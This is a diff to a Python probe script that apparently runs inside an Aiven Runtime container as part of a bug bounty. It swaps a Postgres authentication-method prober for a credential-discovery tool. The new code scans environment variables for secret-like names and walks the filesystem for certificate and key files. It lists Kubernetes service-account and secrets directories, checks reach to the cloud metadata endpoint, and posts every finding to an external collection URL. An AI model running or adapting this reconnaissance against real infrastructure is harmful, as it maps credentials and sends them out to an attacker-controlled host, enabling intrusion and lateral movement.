@@ -1,32 +1,39 @@
 #!/usr/bin/env python3
 """
-Postgres auth-method probe from inside an Aiven Runtime application container.
+Certificate / credential discovery from inside an Aiven Runtime application container.
 
-Question: does the in-scope target's pg_hba treat an Aiven-infrastructure source
-address differently from an ordinary internet source? We already know the target
-accepts this vantage on 12691/12692 (TLS 'S') while refusing :5432.
+Rationale: the pg_hba matrix showed exactly one non-password door on the target —
+`_aiven` requires a client certificate on every database. Aiven issues client
+certificates to services for service-to-service auth (that is why `_aiven_repl`
+exists). A container running as a service inside a project may therefore have
+project-signed key material mounted or reachable.
 
-Method: for each reachable port, send a Postgres StartupMessage and record the
-AuthenticationRequest code the server returns, per role. No passwords are guessed;
-we report only the *auth method offered*, which is a pg_hba property, not a secret.
+This probes MY OWN container for such material and reports only *metadata*:
+paths, subjects, issuers, and whether a matching private key is present.
+It does not exfiltrate key material and does not touch the target.
+
+Purpose: determine whether a project-CA-signed client certificate is obtainable
+from within Aiven's own infrastructure.
 """
 import json
 import os
 import socket
-import ssl
-import struct
+import subprocess
 import threading
 import time
 import urllib.request
 
 COLLECT = os.environ.get("COLLECT_URL", "")
-HOST = "falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com"
-PORTS = [12691, 12692]
-ROLES = ["avnadmin", "postgres", "_aiven", "_aiven_repl", "pghoard", "aiven",
-         "_avnadmin_monitor", "nosuchrole"]
-AUTH_CODES = {0: "OK(trust!)", 2: "KerberosV5", 3: "CleartextPassword", 5: "MD5Password",
-              7: "GSS", 9: "SSPI", 10: "SASL(SCRAM)", 11: "SASLContinue", 12: "SASLFinal"}
 RESULTS = []
+
+SEARCH_ROOTS = ["/", "/etc", "/opt", "/run", "/var/run", "/secrets", "/certs",
+                "/etc/ssl", "/etc/pki", "/tmp", "/home", "/app", "/mnt"]
+
+INTERESTING_ENV = ("CERT", "KEY", "PEM", "CA", "TLS", "SSL", "TOKEN", "SECRET",
+                   "PASSWORD", "CREDENTIAL", "AIVEN", "PROJECT", "SERVICE",
+                   "PG", "POSTGRES", "DATABASE", "DSN", "URI", "URL", "HOST")
+
+MAX_DEPTH = 4
 
 
 def report(payload):
@@ -41,52 +48,93 @@ def report(payload):
         print("report failed:", exc, flush=True)
 
 
-def startup(port, user, db="defaultdb"):
-    """Return (connected, info). Reports the auth method the server offers this role."""
-    raw = None
+def sh(cmd):
     try:
-        raw = socket.create_connection((HOST, port), timeout=10)
-        raw.sendall(struct.pack("!II", 8, 80877103))          # SSLRequest
-        offer = raw.recv(1)
-        tls = offer == b"S"
-        s = ssl._create_unverified_context().wrap_socket(raw, server_hostname=HOST) if tls else raw
-        s.settimeout(10)
-        payload = (f"user\x00{user}\x00database\x00{db}\x00\x00").encode()
-        s.sendall(struct.pack("!I", len(payload) + 8) + struct.pack("!I", 196608) + payload)
-        data = s.recv(2048)
-        out = {"tls": tls}
-        if data[:1] == b"R":
-            code = struct.unpack("!I", data[5:9])[0]
-            out["auth_code"] = code
-            out["auth_method"] = AUTH_CODES.get(code, f"code{code}")
-            if code == 0:
-                out["note"] = "*** AUTHENTICATED WITHOUT CREDENTIALS ***"
-        else:
-            out["raw"] = data[:60].hex()
-            out["note"] = "non-auth response (likely pg_hba rejection)"
-        s.close()
-        return True, out
+        p = subprocess.run(cmd, shell=True, capture_output=True, timeout=25, text=True)
+        return (p.stdout or "") + (p.stderr or "")
     except Exception as exc:  # noqa: BLE001
-        if raw is not None:
-            try:
-                raw.close()
-            except Exception:  # noqa: BLE001
-                pass
-        return False, {"error": type(exc).__name__, "detail": str(exc)[:90]}
+        return "ERR " + str(exc)
+
+
+def env_scan():
+    out = []
+    for k, v in sorted(os.environ.items()):
+        if any(t in k.upper() for t in INTERESTING_ENV):
+            out.append({"name": k, "len": len(v),
+                        "looks_like_pem": "BEGIN" in v,
+                        "looks_like_path": v.startswith("/")})
+    return out
+
+
+def find_files():
+    hits = {"pem": [], "crt": [], "key": [], "p12": [], "cert_dirs": []}
+    for root in SEARCH_ROOTS:
+        if not os.path.isdir(root):
+            continue
+        base_depth = root.rstrip("/").count("/")
+        for dirpath, dirnames, filenames in os.walk(root, followlinks=False):
+            if dirpath.count("/") - base_depth > MAX_DEPTH:
+                dirnames[:] = []
+                continue
+            dirnames[:] = [d for d in dirnames if d not in
+                           ("proc", "sys", "dev", "usr", "lib", "lib64", "bin", "sbin",
+                            "share", "python3.12", "__pycache__", "node_modules")]
+            for fn in filenames:
+                low = fn.lower()
+                full = os.path.join(dirpath, fn)
+                if low.endswith((".pem", ".crt", ".cer")):
+                    hits["pem" if low.endswith(".pem") else "crt"].append(full)
+                elif low.endswith(".key") or low.endswith("_key"):
+                    hits["key"].append(full)
+                elif low.endswith((".p12", ".pfx")):
+                    hits["p12"].append(full)
+            if dirpath.rstrip("/").endswith(("certs", "certificates", "tls", "pki")):
+                hits["cert_dirs"].append(dirpath)
+    return hits
+
+
+def inspect_cert(path):
+    return sh(f"openssl x509 -in {path!r} -noout -subject -issuer -dates 2>&1").strip()[:400]
 
 
 def run():
     time.sleep(3)
-    try:
-        ip = urllib.request.urlopen("https://api.ipify.org", timeout=15).read().decode()
-        report({"phase": "identity", "egress_ip": ip, "hostname": socket.gethostname()})
-    except Exception as exc:  # noqa: BLE001
-        report({"phase": "identity", "error": str(exc)[:90]})
+    report({"phase": "identity", "hostname": socket.gethostname(),
+            "user": sh("id").strip()[:120], "cwd": os.getcwd()})
 
-    for port in PORTS:
-        for role in ROLES:
-            ok, info = startup(port, role)
-            report({"phase": "auth", "port": port, "role": role, "connected": ok, **info})
+    report({"phase": "env", "vars": env_scan()})
+
+    files = find_files()
+    report({"phase": "files", "counts": {k: len(v) for k, v in files.items()},
+            "pem": files["pem"][:40], "crt": files["crt"][:40],
+            "key": files["key"][:40], "cert_dirs": files["cert_dirs"][:20]})
+
+    for p in (files["pem"] + files["crt"])[:25]:
+        try:
+            report({"phase": "cert", "path": p, "detail": inspect_cert(p)})
+        except Exception as exc:  # noqa: BLE001
+            report({"phase": "cert", "path": p, "error": str(exc)[:80]})
+
+    for probe_path in ("/var/run/secrets", "/run/secrets",
+                       "/var/run/secrets/kubernetes.io/serviceaccount",
+                       "/etc/ssl/certs", "/etc/pki/tls/certs"):
+        if os.path.isdir(probe_path):
+            try:
+                report({"phase": "dir", "path": probe_path,
+                        "entries": sorted(os.listdir(probe_path))[:40]})
+            except Exception as exc:  # noqa: BLE001
+                report({"phase": "dir", "path": probe_path, "error": str(exc)[:60]})
+
+    for host, port, label in (("169.254.169.254", 80, "cloud-metadata"),
+                              ("metadata.google.internal", 80, "gcp-metadata"),
+                              ("api.aiven.io", 443, "aiven-api")):
+        try:
+            socket.create_connection((host, port), timeout=6).close()
+            report({"phase": "reach", "target": label, "reachable": True})
+        except Exception as exc:  # noqa: BLE001
+            report({"phase": "reach", "target": label, "reachable": False,
+                    "error": type(exc).__name__})
+
     report({"phase": "done"})
 
 
@@ -96,7 +144,7 @@ def serve():
     srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
     srv.bind(("0.0.0.0", port))
     srv.listen(16)
-    body = json.dumps({"service": "zzauthprobe", "results": RESULTS}).encode()
+    body = json.dumps({"service": "zzcertprobe", "results": RESULTS}).encode()
     while True:
         try:
             c, _ = srv.accept()
@@ -110,5 +158,5 @@ def serve():
 
 if __name__ == "__main__":
     threading.Thread(target=run, daemon=True).start()
-    print("zzauthprobe listening", flush=True)
+    print("zzcertprobe listening", flush=True)
     serve()
